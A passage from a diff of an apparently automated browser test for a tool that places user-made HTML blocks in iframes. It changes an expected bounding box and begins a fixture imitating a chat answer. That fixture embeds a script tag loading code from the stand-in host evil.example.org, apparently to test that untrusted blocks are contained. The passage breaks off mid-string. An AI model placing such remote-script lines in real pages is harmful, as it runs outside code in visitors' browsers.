@@ -51,7 +51,7 @@ try {
   await page.waitForTimeout(400);
   check('an example is added with one click, and it moves', first !== '' && first !== (await where()), first);
   const box = await page.locator('iframe.block').boundingBox();
-  check('it takes the strip at the bottom, beside the open panel', box.height === 130 && box.y === 670 && box.width === 1280 - 340, JSON.stringify(box));
+  check('it takes the strip at the bottom, beside the open panel', box.height === 80 && box.y === 720 && box.width === 1280 - 340, JSON.stringify(box));
 
   // What a chat answers, fences included, fills the fields by itself.
   const nosy = `Aquí tienes:\n\`\`\`html\n<!-- frii-block\nname: Curioso\nplace: top-left\nwidth: 300\nheight: 120\nclick: yes\n-->\n<button id="b">0</button><pre id="out"></pre><img src="https://pictures.example.org/a.gif"><script src="https://evil.example.org/x.js"></script><script>
